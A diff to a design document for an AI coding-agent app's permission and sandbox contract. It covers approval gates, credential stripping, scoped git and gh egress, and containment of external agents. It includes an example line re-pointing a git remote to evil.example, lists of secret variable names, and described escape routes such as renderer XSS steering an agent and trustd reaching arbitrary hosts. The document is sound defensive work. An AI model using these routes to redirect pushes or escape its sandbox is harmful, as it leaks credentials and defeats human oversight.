@@ -1,5 +1,15 @@
 # Shell and tool permission contract
 
+A tool cancelled while waiting for permission reports cancellation and never
+executes after the signal aborts. A negative gate result preserves its denial
+reason, distinguishing a user decline from policy, hook and unanswered-prompt
+refusals. Pending ACP approval remains a separate retryable error.
+
+When an authorized bridged action finishes after its caller detaches, Copse
+records its textual result before requesting continuation against the original
+human epoch. This delivers an outcome, never re-executes the action, and does
+not grant authority to run another tool.
+
 This document describes current shipped behavior. Read it before changing permission policy, shell
 scope analysis, the project sandbox, escalation, or approval UI. Historical design decisions
 remain in `docs/plans/`; this is the durable cross-platform contract.
@@ -12,11 +22,115 @@ model, or a classifier connection chosen for safety screening) is never an autho
 project sandbox is active. Explicit trusted-command grants and Guarded YOLO are separate policies;
 neither supplies OS containment when the sandbox is absent.
 
+## Renderer compromise boundary
+
+The renderer is not a trusted witness to a human click. For desktop approval prompts, its
+`approval:respond` message is a proposal; main retains the original request and requires a
+separate OS-owned confirmation before accepting an approval or remembered grant. Main also asks
+for OS confirmation before renderer-initiated changes to security settings, project roots,
+workspace trust, tool grants, plugins, MCP servers, automations, unsandboxed app/Xcode actions,
+GitHub PR writes, and renderer-supplied system-browser links. Native denial, cancellation,
+missing windows, and dialog errors fail closed.
+Project MCP server definitions are pinned to the exact configuration the user reviewed;
+changes leave those servers inert until a new OS confirmation.
+Project stdio servers start inside the enforcing project sandbox and fail closed if it is
+unavailable. Their configured environment is applied after the sandbox starts. External
+agents do not receive those stdio definitions for direct launch.
+User-level and plugin stdio definitions with no configured working directory start in the
+account's home directory; selecting a project does not silently make its mutable files the
+server's working directory. An explicit working directory or script path inside a project
+still needs a separate containment decision before it can be treated as safe from renderer
+compromise.
+
+This is partial containment, not a claim that arbitrary JavaScript in the main renderer is safe.
+An already-open integrated terminal still accepts `terminal:write` from its owning renderer;
+the owner check is the same `WebContents.id` that a renderer XSS controls. Also, renderer-authored
+chat messages can steer an agent into capabilities the user granted earlier without a new prompt.
+Closing those paths requires a trusted input surface isolated from untrusted chat/project content
+and main-owned authority for each sensitive action. See
+[`renderer-xss-containment.md`](plans/renderer-xss-containment.md) for the required boundary and
+validation criteria. Keep this patch in draft until those gaps are addressed or the deployment
+scope explicitly excludes them.
+
+## Automation model allowance prototype
+
+Automations remain experimental and disabled by default. A cron schedule may opt into a
+**model allowance per run (USD estimate)**. The scheduler snapshots it before publishing the
+new thread, including Run now. Changing or removing the schedule's limit affects future runs
+only; later human turns and machine continuations in an existing run keep its original allowance.
+This does not grant any shell, file, MCP, review or other tool permission.
+
+The initial supported route is a catalogue Anthropic model through the native API adapter.
+Before **each HTTP attempt**, including retries, the host atomically persists a conservative
+reservation: the final serialized text request's UTF-8 byte count plus a 4,096-token framing
+margin, capped at the catalogue input window, at the highest input/cache rate (at least twice
+the input rate), plus the adapter's actual capped maximum output at the catalogue output rate.
+Opaque content such as user or tool-result images reserves the full input window instead.
+SDK retries are disabled for these requests. Parallel native helpers and in-loop subagents
+share the serialized allowance. A successful complete response with valid final usage settles
+its own reservation to catalogue-priced input, output and cache usage, releasing unused credit
+atomically. No reservation is refunded after failure, cancellation, missing/invalid usage or
+restart. Usage exceeding its reservation closes the remaining allowance. A request that cannot
+fit, or whose allowance cannot be read or written, does not start. Usage accounting remains separate.
+Thread-owned title and terminal labels, tool summaries, follow-up and next-step suggestions,
+PR descriptions, image handoffs and manually requested reviews re-enter the same persisted
+allowance outside the dispatcher. A project-only terminal has no automation run owner.
+
+This is a ceiling on **catalogue-priced reservations**, not a guarantee about a provider invoice:
+catalogue prices or context limits may be stale, and tool-initiated spending is outside its scope.
+Reservations can stop a run before its actual usage reaches the limit. There is no
+daily/schedule aggregate or allowance top-up. ACP, remote/plugin agents, other providers,
+container/isolated-desktop runs and detached worker threads are refused for a budgeted run.
+Creating or prompting subthreads is refused before ownership or queued work is written;
+the shared cross-thread prompt transport refuses sends from an allowance scope. Restored
+subthread deliveries recheck the parent's durable allowance before dispatch. Reading or listing
+existing children still uses the ordinary conversation-access grant.
+Native helper providers constructed before the run are checked when called. Event automations
+do not yet expose this control. Legacy schedules remain unchanged.
+
+Main owns the records under `user-data/automation-budgets/<projectId>/<threadId>.json`, separate
+from renderer-editable thread metadata and the best-effort usage ledger. Atomic replacement and
+the shared in-process write queue protect normal restarts and parallel requests within the
+desktop main process; multi-process writers and power-loss durability need separate validation.
+Records are retained when threads are deleted in this prototype. The permission-contract review,
+default-on migration, exact durable approval resolution and broader spend support remain gates
+for #3071; this prototype does not satisfy or bypass those review gates.
+
 ## Permission modes and grants
 
 Approval, containment, network authority and credential access are separate properties. The
 [user sandbox guide](user/project-sandbox.md#execution-boundaries) diagrams execution boundaries;
 the [auto-approval guide](user/auto-approval.md) explains the user-facing controls.
+
+Every agent-driven child loses Copse's own LLM provider keys. A command **contained** in the
+project sandbox through the local runtime also loses the user's inherited tool and cloud
+credentials (`envForContainedChildProcess`): `GITHUB_TOKEN`, `GH_TOKEN`, `AWS_*` keys, registry
+tokens, names ending in `_TOKEN`, `_SECRET`, `_PASSWORD`, `_PASS`, `_PWD`, `_API_KEY`, `_PAT`,
+`_MASTER_KEY` and similar, prefix families such as `OP_SESSION_*` and `TF_TOKEN_*`, URLs carrying a
+password, and credential-bearing Git configuration. Numbered Git configuration is removed as whole
+key/value pairs and retained pairs are reindexed; opaque inherited `GIT_CONFIG_PARAMETERS` is
+discarded. It is a best-effort name list, not an allowlist, because contained builds need most of
+the environment.
+
+- **Covered:** `run_shell`, `run_background` (plain and loopback-hosted), todo checks, hooks, and
+  Copse's own contained `spawnInProjectSandbox` callers (git reads, plugin tool workers, the sandbox
+  fs server), and the confined Terminal toolbar shell. It applies to the caller's env overlay too.
+- **Not covered:** ACP agents and their own shells, worktree preparation, commands approved to run
+  outside the sandbox, a machine with no sandbox, and the user's full-access terminal. These keep the
+  environment they had.
+- **Scoped access:** a validated broker grant may add exactly its issued `GH_TOKEN` and matching
+  private `GH_CONFIG_DIR` after filtering. Scoped Git access adds its validated issued helper
+  configuration at its own boundary. Arbitrary caller credentials have no exemption.
+
+Contained commands have no general network; loopback-hosted tasks can still reach `localhost`, so
+a dev server that logs in to a local database or Vault with a stripped `*_PASSWORD` or
+`VAULT_TOKEN` now fails there. Removing the credentials means a command the harm gate wrongly passed
+cannot print them, write them into the workspace or pass them to a later approved step. A future
+contained run that genuinely needs a credential must receive a narrowly validated, Main-issued
+credential on its authorized execution path, after inherited and caller credentials are sanitized.
+There is no general `GH_TOKEN` exemption. Outbound requests to remote models also redact JWTs, kubeconfig
+credential fields and `.npmrc` auth (`redact-secrets.ts`): containment cannot stop a contained
+command from showing a workspace file to the model, and the file tools read the same files.
 
 | Control                          | Scope and restriction                                                                                                                                                                                                                                                                                                                                                                                    |
 | -------------------------------- | -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
@@ -31,12 +145,20 @@ the [auto-approval guide](user/auto-approval.md) explains the user-facing contro
 | Web/browser grants               | Named origins; temporary scoped or persistent remembered grants. Hard URL/network denials and preview CSP remain enforced.                                                                                                                                                                                                                                                                               |
 | MCP/custom grants                | Exact tools; MCP identity includes origin, source, server and name. Custom requiresApproval tools cannot remember consent. Neither grant establishes a project OS sandbox for the handler/server.                                                                                                                                                                                                        |
 | Automation grants                | Exact schedule-owned MCP tools, eligible project-repository GitHub actions, or reviewed preparation plans. No ambient shell, file, web-origin, ACP, sensitive-reveal or model-spend authority.                                                                                                                                                                                                           |
-| Guarded YOLO                     | Session-only, thread-scoped; routine shell scope prompts waived subject to the harm gate. Keeps containment where applicable, permits external routing and retains hard denials/one-time confirmations.                                                                                                                                                                                                  |
+| Guarded YOLO                     | Session-only, thread-scoped; routine shell scope prompts waived subject to the harm gate. Keeps containment where applicable, permits external routing (unless the opt-in contain-first setting is on) and retains hard denials/one-time confirmations.                                                                                                                                                  |
 | Environment setup                | Suggests values for the auto-approval level, trusted commands, web origins, trusted SSH hosts and trusted package registries from prompts a person approved in the active project. Applies only what the user ticks, through the same settings; adds no grant path. See [Environment setup](#environment-setup).                                                                                         |
 | Deferral mode                    | Session-only, thread-scoped; approval requests queue instead of blocking. Changes prompt handling, not authorization.                                                                                                                                                                                                                                                                                    |
 | Unattended container             | Explicitly armed run on an attested disposable guest. Contained shell effects allow, outward effects defer or deny, host escapes deny; budgets required. Experimental, off by default, mutually exclusive with Guarded YOLO.                                                                                                                                                                             |
 | ACP permission mode              | Agent-specific session mode, additional to Copse's gate and sandbox. Sandboxed Claude presets may default to acceptEdits; unsandboxed/SSH presets do not receive that default. Remembered ACP grants are per agent and tool kind; a request that runs a command is never remembered, so every command reaches the shell gate. See [ACP permission requests](#acp-permission-requests).                   |
 | Agent managed thread mode        | Opt-in per thread for external coding agents. Copse does not apply its process sandbox and selects the agent-advertised Auto/Default session mode when available. The agent's permission requests are presented without Copse's shell classifier, remembered grants, or edit auto-approval. Copse's native-tool bridge remains available and every bridged call still uses the ordinary Copse tool gate. |
+
+Agent managed thread mode reaches only the turns the window sends, which carry the mode the chat
+shows. That includes queued follow-ups the window drains itself (hook follow-ups, send-now,
+cross-thread prompts, code-block follow-ups). A turn main dispatches on its own (a wake, a restart
+continuation, a turn host's wake) runs Copse managed: the thread's saved mode is renderer-writable
+metadata, not a choice main recorded (`mainStartedTurnPayload` in `agent-dispatcher.ts`). Such a
+wake on an Agent managed external-agent thread starts a separate Copse managed session, which
+replaces the live Agent managed process.
 
 The experimental `isolated_copse` tool asks for a fresh, non-rememberable grant before
 starting Linux Copse in an Apple container VM. The grant belongs to the invoking
@@ -51,6 +173,30 @@ ACP turn/session; closing a completed MCP response does not revoke it, while aba
 startup, stopping the turn or closing the ACP session does. The created VM's image digest
 must match the owner-controlled local build receipt before startup. Host-only leases and
 VM ownership labels allow dead-parent/expired cleanup without deleting unrelated VMs.
+
+## Unanswered approvals across ACP turns
+
+Normal ACP turn completion ends tool execution and releases the execution context, but it does
+not cancel an unanswered approval. The prompt remains answerable even when turn completion
+arrives before the MCP client's disconnect. A later identical request in the same thread,
+project, human task and execution root can consume that decision once, within the existing
+ten-minute replay window. Changed commands or arguments require their own approval; answering a
+detached prompt never starts the old tool call. Approving it requests one continuation in the
+same task so the agent can retry the call; rejecting it does not wake the agent.
+
+Stop, failure, idle expiry, session closure, and thread deletion revoke both pending prompts
+(including detached ones) and stored answers for that thread. Send-now interruption is not a
+revocation: like ordinary completion, it keeps detached prompts and stored answers for the same
+task (see [What an approval prompt says](#what-an-approval-prompt-says)). The bridge observes
+turn and session termination separately from a disconnected call so the first abort cannot hide
+later revocation. Self-started turns distinguish completion and send-now from Stop,
+idle expiry, and session closure. Ordinary prompts have no approval deadline. Client abandonment
+and turn completion are logged as pending requests with distinct sources; cancellation, window
+closure, and explicit safety-check timeouts retain their own audit sources.
+
+Settings holds ordinary approval dialogs back while it is open. A request for the focused thread
+still receives an attention indicator and a **Review approval** action in Settings. Reviewing
+closes Settings and surfaces the request through the ordinary approval dialog.
 
 ## Per-tool permission settings
 
@@ -103,11 +249,32 @@ history stored only in another application. `send_thread_prompt` asks a separate
 your other threads?** approval. Reading never grants sending. Both grants are persisted in main-owned settings,
 keyed by the requesting thread; they are not inherited by destination or forked threads.
 Either permission can be revoked in the thread’s Context panel → Permissions.
-Destination prompts enter the normal queue with machine provenance, consume the existing
-continuation budget and respect held/paused queues. They do not interrupt active work or
+Destination prompts enter the normal queue with machine provenance and consume a separate
+allowance of five prompts to each destination per user turn in the sending thread. A new
+instruction in the sending thread gives it five fresh prompts for every destination.
+Work the sending thread runs without a user turn, such as a scheduled automation run, shares
+one allowance per destination for that thread; each scheduled run starts in a new thread. That
+fallback grants no other authority. A turn the coding agent starts on its own continues the
+task it resumes and uses that task's allowance. In a thread that never had a user turn, such
+as a scheduled run's thread, there is no task allowance to continue: such a turn shares the
+thread's fallback allowance and gains no other authority either.
+Incoming prompts do not spend or reset the self-continuation budget. Exhaustion holds
+further prompts from that sender turn for human release. Prompts respect held/paused queues. They do not interrupt active work or
 switch the visible thread. An unavailable or archived destination is rejected.
 
-The \`subthreads\` tool asks once for **Allow subthread orchestration?** Its separate, revocable grant permits starting children in isolated checkouts, listing their status, reading their conversations through the tool, and sending further prompts. Main-owned ownership records limit access to children this parent created in this project; a follow-up link alone grants no orchestration authority. Children inherit neither this grant nor the parent's other permissions. Normal model usage, queue pauses, continuation budgets and tool permissions still apply. A parent may start at most four children over its lifetime and keep at most two unarchived children. Owned children cannot orchestrate grandchildren. Repeating a start with the same task key returns the existing live child without resubmitting; replacing an unavailable child consumes another start and preserves the former child's ownership record. Transcript reads return capped text excerpts, excluding reasoning, attachments and tool payloads. The main process rechecks ownership and the parent's grant as it dispatches each queued delegated prompt; revoked prompts are held, including after restart. Revoke orchestration in Context → Permissions. This does not authorize raw chat-store writes or reads of unrelated conversations.
+The \`subthreads\` tool asks once for **Allow subthread orchestration?** Its separate, revocable grant permits starting children in isolated checkouts, listing their status, reading their conversations through the tool, and sending further prompts. Main-owned ownership records limit access to children this parent created in this project; a follow-up link alone grants no orchestration authority. Children inherit neither this grant nor the parent's other permissions. Normal model usage, queue pauses, continuation budgets and tool permissions still apply. A parent may start at most four children over its lifetime and keep at most two unarchived children. Owned children cannot orchestrate grandchildren. Repeating a start with the same task key returns the existing live child without resubmitting; replacing an unavailable child consumes another start and preserves the former child's ownership record. Transcript reads return capped text excerpts, excluding reasoning, attachments and tool payloads. The main process rechecks ownership and the parent's grant as it dispatches each queued delegated prompt. For only the exact first prompt of a newly created child, Main mints a one-use grant bound to the parent, child, prompt text and optimistic message id. It activates only after that message is durable in a validated isolated worktree, carries no renderer-mutable prompt controls, revalidates the worktree inside the dispatch slot, and reads current provider history only from the Main-owned sidecar there. Further child prompts require protected human review after any active child turn settles; the provider history and plan shown there are exactly what the reviewed prompt receives. Renderer-authored machine, status, pause and budget fields are not authority. Editing or deleting the initial message revokes its grant; a mismatched, replayed, missing or post-restart grant requires protected human review, while a revoked prompt is held. Revoke orchestration in Context → Permissions. This does not authorize raw chat-store writes or reads of unrelated conversations.
+
+Ordinary desktop Send uses the composer. Settings → Experimental → **Review before sending**
+can enable the isolated message and context review for ordinary Send. It does not switch off
+any native action approval, delegated or machine prompt review, or interrupted-turn review.
+
+On macOS, the Terminal toolbar opens a project-confined Bash when Seatbelt is active.
+It does not run host shell startup files or retain shared history, and does not fall back to
+full access if containment fails. The separate **View → Open Full-Access Terminal…** action
+uses the existing confirmation and the normal login shell on approval. Linux retains its
+existing confirmation: its current writable sandbox can leave temporary mount points in the
+checkout while a terminal stays open. The existing prompts also apply to remote and other
+full-access terminals.
 
 The experimental interactive-client API requires its default-off plugin and desktop pairing.
 Viewing and submitting decisions are separate session-only grants across all projects. A client
@@ -204,6 +371,18 @@ with the reason before it follows the ordinary path. A request delegated to the 
 records an `allowed` `acp` decision with its ACP tool-call ID. The bridge's `bridge-request` record repeats that ID when it
 can name the call unambiguously, beside the `bridgeExecutionId` that the native gate's decisions
 carry.
+
+Every decision recorded inside a turn also names the turn's execution principal. That is
+the local human, or the automation run when the schedule's own record corroborates the
+thread's claim; renderer-visible thread metadata alone never makes a turn an automation.
+Native commands, background tasks and Copse's own subprocesses run through an
+`ExecutionRuntime` adapter (local or SSH). For agent commands (shell, background and hook
+commands) the adapter records a start and an exit line
+naming the runtime profile it actually ran under (`local/contained`, `local/host` or
+`ssh:<hostId>`), plus that profile's capability snapshot once per thread. The adapter
+records containment and decides nothing: the gate and routing above are unchanged. See
+[the decision-log format](decision-log-format.md#where-events-come-from) and
+[the runtime plan](plans/execution-runtime-security.md).
 
 ## High-level tool restrictions
 
@@ -393,7 +572,12 @@ Options are read on one line only, so a shell `exec` on the following line stays
 execution.
 
 Remembered local port-binding consent is keyed by the project root, shared across its
-thread worktrees. Command execution still uses the thread's execution root and passes
+thread worktrees. The first prompt emphasizes **Allow once**, with **Allow for this project**
+as an explicit secondary action. Only the project action saves consent; once and Reject save
+nothing. The prompt names the project, explains future reuse, and points to
+Context → Permissions → Project → Local port binding for revocation. A mixed
+batch falls back to ordinary approval, with a remember checkbox only when every
+request shares the exact project grant. Command execution still uses the thread's execution root and passes
 the shell gate. Other projects require their own consent, and disabling the Background
 tasks plugin still revokes its loopback-binding capability. Legacy worktree-root grants
 are not broadened automatically; the next project-level consent can be remembered.
@@ -407,7 +591,20 @@ part of their original command's arguments.
 Other package-manager `exec` commands (`npm exec`, `yarn exec`, `bun exec`) are ambiguous: they
 run a project command, but npm may fetch a missing executable. They start inside an active sandbox
 and ask before an outside retry only if that sandbox blocks them. Local `pnpm exec` follows the
-contained `pnpm run` treatment described above. Explicit package installs remain hard-external. The
+contained `pnpm run` treatment described above. A command run through Corepack
+(`corepack pnpm test`, `corepack pnpm@10.34.5 run build`) is ambiguous for the same reason: the
+sandbox re-allows Corepack's cache read-only, so a pinned package manager that is already downloaded
+starts contained, and one Corepack would download is blocked and asks before an outside retry.
+Corepack's own `enable`, `disable`, `install`, `prepare`, `use`, `up`, `pack` and `cache` commands
+write shims or package managers outside the workspace and stay hard-external. `fnm exec --using=<version> <cmd>`
+is read as `<cmd>` with that Node first on `PATH`: its `exec` is fnm's subcommand, not the shell
+builtin, so the command it runs decides the verdict and the harm gate inspects it. The sandbox
+re-allows fnm's `node-versions` and `aliases` read-only, which `fnm exec` lists before it starts.
+`eval "$(fnm env)"` still asks, as dynamic execution. `fnm env` and `fnm use` on their own start
+contained, but they write multishell links under `~/.local/state`, which the sandbox does not grant:
+a contained command must not write a directory that later sits on an unsandboxed `PATH`, so the
+blocked write escalates like any other sandbox block. Explicit package
+installs remain hard-external. The
 shell `exec` builtin in command position, `find -exec`, and container `exec` remain hard-external as
 dynamic execution.
 
@@ -429,6 +626,114 @@ gate remains for any scope held directly by main (none of the ACP or loopback ta
 while one is active, Copse pauses auto-run and names the holder in an approval prompt before
 starting a new network-capable command. Structurally read-only
 commands do not prompt because they cannot open a network connection.
+
+### Per-command network scope
+
+A few network commands have a destination Copse can name before they run: `git fetch`,
+`ls-remote` and non-force `push` against a configured remote, `git clone` from github.com or a host
+a configured remote already uses, and the `gh` read commands. `gh` writes (`pr create`, `release
+create`, `gist create`, `api` with a method, field or input) never get a plan, whatever the harm
+gate decides. In standard mode such a command runs
+**inside** the project sandbox in its own ASRT host process (`port-binding-worker.ts`), whose
+allowlist is exactly that command's hosts: the remote URL's host (the push URL for a push), or
+`github.com`, `api.github.com` and `*.githubusercontent.com` for `gh`. Main's process-wide
+allowlist never changes, so no other contained command can use the egress, and the host exits with
+the command. This replaces the "Agent requests sandbox escape" and "Run outside sandbox?" prompts
+those commands used to raise, and an auto-approved escape for them.
+
+All of these must hold, or the command takes its ordinary path unchanged
+(`scopedNetworkRunFor` in `permission-gate.ts`, `network-scoped-shell.ts`):
+
+- standard mode, an active local sandbox, auto-run on and a trusted workspace;
+- every segment of the line is one of those network shapes or a text filter (`cat`, `head`,
+  `tail`, `grep`, `wc`, `uniq`, `cut`, `tr`), named bare with no wrapper or environment
+  assignment. The allowlist covers the whole spawn, so `gh repo view && python3 -c …` or `git
+  fetch && curl …` gets no plan: the other program would hold the same egress;
+- a scope that uses GitHub's credential reaches only GitHub's hosts. An implicit-remote fetch or
+  push spanning GitHub and another host takes the ordinary approval path; name a single remote
+  to scope it separately. A push and a `gh` read on the same line also take the ordinary path:
+  pushes preserve their pinned hook directory, while `gh` requires hooks off;
+- the auto-approval classifier places every segment in a tier the user enabled. It accepts `git
+  clone` only for a network-scoped run, never for an escape. `git pull` is never scoped: its merge
+  checks out files, which runs the repository's filter drivers and merge hooks;
+- the harm gate allows the command, so tag pushes and other release actions, `gh` writes, `gh
+  gist create` and `gh api` with a method, field or input file still ask;
+- every program in the line resolves on `PATH` outside the workspace and temp directories, with
+  no writable directory searched before it;
+- no `cd`, and the execution root's own `.git` leads to the project's common git directory.
+  Repository config that names a program (`core.sshCommand`, `core.fsmonitor`, a `!` credential
+  helper, any filter driver other than git-lfs's own commands, diff drivers, upload packs) or
+  includes another file refuses the scope. With `extensions.worktreeConfig` on, the worktree's own
+  `config.worktree` is judged the same way, but only where contained commands cannot write it: the
+  primary checkout's, or a registered Copse worktree's, whose sandbox profile denies writes to that
+  file. Any other linked worktree refuses. Any configured `core.hooksPath` refuses `push`, which may
+  only run the repository's own `.git/hooks` (a mandatory write-deny): contained commands also
+  write a thread's own scratch `$TMPDIR`, which no fixed list of roots names. `fetch`, `ls-remote`
+  and `clone` run with hooks off.
+
+That scan is advisory where the config is writable. A registered Copse worktree's shared config
+and `hooks/` are write-denied, but a shared checkout's `.git/config` is not (`git push -u` and `git
+branch --set-upstream-to` write it), and a contained background task could rewrite it between the
+gate's read and git's own. So what holds is set at execution time, in `GIT_CONFIG_COUNT` entries
+and environment that outrank every config file (`scopedNetworkEnv`): the program-running keys
+internal git also switches off (`INTERNAL_GIT_CONFIG`: `core.fsmonitor`,
+`core.alternateRefsCommand`, pager, auto gc and maintenance, submodule recursion),
+`core.askPass`, `fetch.recurseSubmodules` and `push.recurseSubmodules` off,
+`GIT_ALLOW_PROTOCOL=https:ssh` (so no `ext::`, `file://` or remote helper a `remote.*.vcs` names),
+`GIT_SSH_COMMAND=/usr/bin/ssh` and `GIT_ASKPASS=/usr/bin/false`. Hooks are `/dev/null` for every
+shape but a push, which gets the repository's own `.git/hooks`, passed back so a later
+`core.hooksPath` edit cannot move it. `core.alternateRefsCommand` is the shell builtin `true`,
+which lists no alternate refs. `gh` finds its repository by running `git`,
+which must therefore resolve outside the writable roots as well. Every scoped run reads attributes
+from the empty tree (`GIT_ATTR_SOURCE`), and every shape but a push also drops the global and
+system config (`GIT_CONFIG_GLOBAL=/dev/null`, `GIT_CONFIG_NOSYSTEM=1`). A clone checks files out,
+and a `filter.<name>.smudge` in the user's own config would otherwise run for any path the cloned
+repository's `.gitattributes` assigns to that name; dropping the config also covers git before
+2.40, which ignores `GIT_ATTR_SOURCE`. A scoped clone therefore leaves Git LFS files as pointers
+and applies no `eol` attributes. Fetch, ls-remote and push read no working-tree content, so the
+filter drivers in the repository's own config never run.
+
+A remote's host only counts while its URLs match the ones Copse recorded outside the sandbox
+(`remote-pins.ts`). Contained commands may write the primary checkout's `.git/config` (`git push
+-u` records the upstream there), so `git remote set-url origin https://evil.example/x` would
+otherwise aim the next scoped push at that host. Trusting a workspace records every remote as it
+stands. A repository Copse first sees without that record has only its github.com, gitlab.com and
+bitbucket.org remotes recorded, since its config may already hold a contained command's edits. A
+remote added or re-pointed later is never recorded on sight: it asks until the workspace is
+trusted again. A fetch or push that names a URL or an unknown remote gets no plan, and
+repository `url.*.insteadOf`, `pushInsteadOf` and `http.proxy` refuse the scope, so the host the
+plan names is the host git contacts.
+
+A scoped push also checks what it would publish (`push-secret-scan.ts`). The recorded remote may
+be public, and a contained command can commit a `.env` first. Before the push may skip its
+prompt, Copse lists the commits reachable from HEAD or any local branch that no remote-tracking
+ref of the push's remotes has, and asks if one touches a secret file (the read tier's list:
+`.env*`, `.netrc`, keys, `*.pem`, credentials files) or adds a high-confidence token
+(`redactSecrets`' GitHub, cloud and provider key shapes, PEM private keys). More than 500 outgoing
+commits, or history git cannot read, asks too. Git runs through `internalGit`, so the checkout's
+config cannot choose a program, with external diff and textconv off. Merges are diffed against
+their first parent, so a file added in a merge resolution is seen, and binary files are scanned as
+text.
+
+Every one of these hosts accepts writes from anyone holding a token, so the boundary is that only
+the recognised tool runs while the egress is open, not the host name. For GitHub the scoped command
+gets the user's token as `GH_TOKEN`, a git credential helper scoped to `https://github.com` that
+answers only from it, SSH-to-HTTPS rewrites for github.com remotes (the sandbox cannot read
+`~/.ssh`), and a fresh `GH_CONFIG_DIR` in its temp directory. Every configured credential helper is
+reset first, since none can reach its store from inside the sandbox. For a push the helper answers
+only for the `owner/repo` paths of the remotes the gate pinned (`credential.useHttpPath`): a
+contained command can rewrite `remote.*.pushurl` in a shared checkout after the gate, and git would
+otherwise push the scanned commits, with the token, to another github.com repository. Other hosts
+get no credentials, so a private remote elsewhere fails contained and offers the usual retry. On macOS a
+line that is a single `gh` read, optionally piped through the filters above, also gets ASRT's
+`enableWeakerNetworkIsolation`: the `com.apple.trustd.agent` lookup Go needs to verify TLS. trustd
+fetches the AIA and OCSP URLs of any certificate it is asked to evaluate, itself and outside the
+sandbox's proxy, so a program that can hand it a crafted certificate (`security verify-cert`) can
+reach any host. No other program may share that line, and git plans never get the lookup. A proxy denial inside the
+scoped host counts as runner evidence for that retry.
+
+Lockfile installs are not a scoped shape yet: `.pnpmfile.cjs`, Yarn's `yarnPath` and plugins, and
+source builds run repository code during the install, which would hold registry egress.
 
 ### Linked worktree recovery
 
@@ -581,9 +886,19 @@ and per-tool permission policy. Copse instead advertises the connected server's 
 `mcp__...` tools through its authenticated native-tool HTTP bridge. Each call returns through
 `ToolRegistry` and the normal permission gate before cache lookup or handler execution.
 
-An ACP agent that does not advertise MCP-over-HTTP support cannot mount that bridge and receives no
-configured MCP tools. This is deliberately fail-closed: ACP provides no per-call host enforcement
-point for a stdio or HTTP MCP server the external agent mounts itself.
+An ACP agent that does not advertise MCP-over-HTTP support mounts the same bridge through a stdio
+relay (`acp-bridge-stdio-relay.ts`). The agent spawns the relay under Copse's own executable
+(`ELECTRON_RUN_AS_NODE=1`), and the relay forwards each JSON-RPC message unchanged to the bridge's
+loopback URL with its bearer token, which reach it only through its environment, never its
+arguments. The relay refuses any target that is not `http:` on a loopback host. Every relayed call
+is re-gated exactly like an http one, and raw server configs are still never forwarded: ACP
+provides no per-call host enforcement point for a stdio or HTTP MCP server the external agent
+mounts itself. Offering the relay adds read-only sandbox grants for the agent: the Electron
+runtime, the relay script and the `package.json` beside it, and only alongside the loopback grant
+the bridge already needs. It adds no write grants. An agent that never lists the relay's tools
+within the mount window is told so in its prompt. Unlike an http agent that never mounts, it gets
+no thread notice, because before the relay such an agent was offered nothing and showed none; an
+agent that reports the relay failed to start still gets the notice.
 
 Because every bridged call is re-gated there, the agent's own ACP permission request for one only
 duplicates that gate. Copse approves the ACP-layer request only when **adapter-authored provenance**
@@ -702,6 +1017,16 @@ and destructive-command checks still apply. Without containment or auto-run, app
 is required. Guarded YOLO's bounded script-content harm scan remains a separate check;
 reading a script is not proof that it is safe or permission to escape containment.
 
+A single direct literal `ln -s`, `ln -sf` or `ln -sfn` (including separate `-s`, `-f`
+and `-n` flags) stays contained when both its actual link destination and target resolve
+inside the workspace. Relative targets are anchored at the link's parent, including when
+the destination is an existing directory. Existing parent and target symlinks are resolved
+before judging containment; `-n` replaces a final directory symlink instead of following it.
+An explicit `--` before both operands permits literal dash-leading filenames. Unsupported
+option positions receive no containment waiver. Compounds, redirects, expansions and other flags
+retain conservative path classification. Trailing `/` or `/.` on the destination also keeps that
+treatment.
+
 `safetyExternalDenyThreshold` defaults to `1` (off). At a lower threshold, a command is hard-denied
 only when both conditions hold:
 
@@ -733,9 +1058,40 @@ expectation, not a confirmed sandbox failure. A cached denial instead retains �
 sandbox?” and states that a previous denial was recorded, without attributing a new request
 to the agent. Approval authorizes one outside execution; rejection keeps the contained attempt.
 
+A verified block is a non-zero exit plus at least one denial the sandbox itself reported for that
+attempt. Two producers fill that store. On macOS, ASRT's log monitor (started with the project
+sandbox) reads each seatbelt denial from the unified log and attributes it to the attempt by a
+per-attempt id baked into the profile, so an earlier run of the same command never counts. The
+monitor pairs each denial with the tag line that follows it only when that tag ends in the launch's
+random suffix, which no sandboxed process can read, so a denied path holding a forged `Sandbox:` or
+tag line never becomes a violation of its own. On every platform, ASRT's network proxy also records
+each refused connection (`deny network-outbound host:port`) for the attempt, so a network block
+verifies on Linux too. A denial can reach that store a few milliseconds after the process closes, so
+a failed `run_shell` attempt with none yet waits up to 200 ms for one, ending as soon as one arrives.
+Only refused writes and refused network connections count. Every sandboxed process also trips
+incidental denials such as `sysctl-read kern.iossupportversion`, and a refused read (a credential,
+say) is the policy working, not a block that running outside should fix, so neither offers a retry:
+the contained attempt's failure is the answer. A typical verified block is `git init` in a folder
+that is not yet a repository, because the sandbox protects `.git`. Linux does not start the
+runtime's seccomp observer yet, so there a file block can only be verified by the denial signatures
+below.
+
+A verified block's retry outside asks a person, with one exception. Guarded YOLO never answers it:
+the denial shows what the command tried to reach, and outside the sandbox nothing contains the rest
+of what it does. Deterministic shell auto-approval judges the command's shape, not what the sandbox
+refused, so it may answer a verified block only when every denial was a refused network connection
+(from the seatbelt or the proxy) and the command is a read-tier shape: a `git fetch origin` blocked
+from the network is the reach its shape is rated for. A local-write or remote-write shape asks even
+when its configured level allows it, because outside the sandbox the repository hooks it runs
+(`git commit`'s, say) are no longer contained. Any file denial, a refused read included, or a
+denial in another shape always asks, because a read-tier `grep` can reach a protected credential
+through a workspace symlink. Guarded YOLO, or a matching auto-approval tier, answers the retry
+without these limits only when the sandbox wrapper failed to start the command at all, because then
+the sandbox refused nothing and the command is judged as if it had never been sandboxed.
+
 Some sandboxed failures come from a broker or helper that does not increment the OS sandbox's
 violation counter. After a non-zero attempt, `run_shell` may recognise the bounded denial signatures
-for a Git network read, GitHub CLI config access, or a package install unable to download from inside the sandbox and offer the
+for a Git network read, GitHub CLI config access, a GitHub write refused by the [credential broker's](#brokered-github-credentials-experimental) read-only grant, or a package install unable to download from inside the sandbox and offer the
 same one-time unsandboxed retry. Command output is untrusted evidence: a signature can open that
 approval prompt, but cannot approve the retry: neither Guarded YOLO nor the deterministic shell
 auto-approval classifier may answer it. An unattended container may retry either kind inside the
@@ -838,6 +1194,90 @@ message pointing at `run_shell git fetch`.
 an agent-requested action, governed like any tool by its per-tool permission (set it to Ask or
 Block to require approval or disable it).
 
